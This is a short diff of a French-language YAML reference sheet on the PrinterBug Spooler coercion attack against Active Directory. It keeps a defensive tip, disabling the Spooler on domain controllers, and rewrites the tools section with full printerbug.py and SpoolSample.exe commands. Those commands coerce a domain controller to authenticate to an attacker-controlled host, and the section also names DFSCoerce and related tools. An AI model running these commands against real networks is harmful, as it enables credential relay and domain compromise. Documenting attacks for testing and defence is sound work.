@@ -34,5 +34,6 @@ sections:
       - "**Parade** : arrêter et désactiver le Spooler sur les contrôleurs de domaine — il y est rarement utile."
   - titre: Outils
     points:
-      - "`python3 printerbug.py domaine.lab/utilisateur:motdepasse dc01.domaine.lab hote-attaquant`"
-      - "`SpoolSample.exe` côté Windows."
+
+      - "`printerbug.py 'domaine.lab/utilisateur:motdepasse@dc01.domaine.lab' hote-attaquant.domaine.lab` (dirkjanm/krbrelayx) — la cible puis l'hôte d'écoute ; `-target-ip 10.0.0.10` si le nom ne résout pas."
+      - "`SpoolSample.exe dc01.domaine.lab hote-attaquant.domaine.lab` côté Windows ; `dfscoerce.py`, `shadowcoerce.py` et `coercer` pour les autres canaux (fiche DFSCoerce)."
